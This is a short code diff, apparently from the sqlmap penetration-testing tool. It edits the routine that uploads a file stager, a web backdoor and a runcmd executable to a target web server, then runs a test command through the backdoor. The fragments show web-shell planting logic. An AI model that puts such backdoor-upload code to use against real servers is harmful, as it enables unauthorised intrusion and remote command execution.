@@ -70,6 +70,7 @@ class Web(object):
         self.webBaseUrl = None
         self.webBackdoorUrl = None
         self.webBackdoorFilePath = None
+        self.webRunCmdFilePath = None
         self.webStagerUrl = None
         self.webStagerFilePath = None
         self.webDirectory = None
@@ -341,6 +342,7 @@ class Web(object):
                         f.write(_)
 
                     self.unionWriteFile(filename, self.webStagerFilePath, "text", forceCheck=True)
+                    os.remove(filename)
 
                     for match in re.finditer('/', directory):
                         self.webBaseUrl = "%s://%s:%d%s/" % (conf.scheme, ("[%s]" % conf.hostname) if conf.ipv6 else conf.hostname, conf.port, directory[match.start():].rstrip('/'))
@@ -384,6 +386,7 @@ class Web(object):
                 _ = "tmpe%s.exe" % randomStr(lowercase=True)
                 if self.webUpload(backdoorName, backdoorDirectory, content=backdoorContent.replace(SHELL_WRITABLE_DIR_TAG, backdoorDirectory).replace(SHELL_RUNCMD_EXE_TAG, _)):
                     self.webUpload(_, backdoorDirectory, filepath=os.path.join(paths.SQLMAP_EXTRAS_PATH, "runcmd", "runcmd.exe_"))
+                    self.webRunCmdFilePath = posixpath.join(ntToPosixSlashes(backdoorDirectory), _)
                     self.webBackdoorUrl = "%s/Scripts/%s" % (self.webBaseUrl, backdoorName)
                     self.webDirectory = backdoorDirectory
                 else:
@@ -412,7 +415,7 @@ class Web(object):
                 self.webBackdoorUrl = posixpath.join(ntToPosixSlashes(self.webBaseUrl), backdoorName)
                 self.webDirectory = directory
 
-            self.webBackdoorFilePath = posixpath.join(ntToPosixSlashes(directory), backdoorName)
+            self.webBackdoorFilePath = posixpath.join(ntToPosixSlashes(self.webDirectory), backdoorName)  # Note: in case of ASP it's not the directory of the file stager
 
             testStr = "command execution test"
             output = self.webBackdoorRunCmd("echo %s" % testStr)
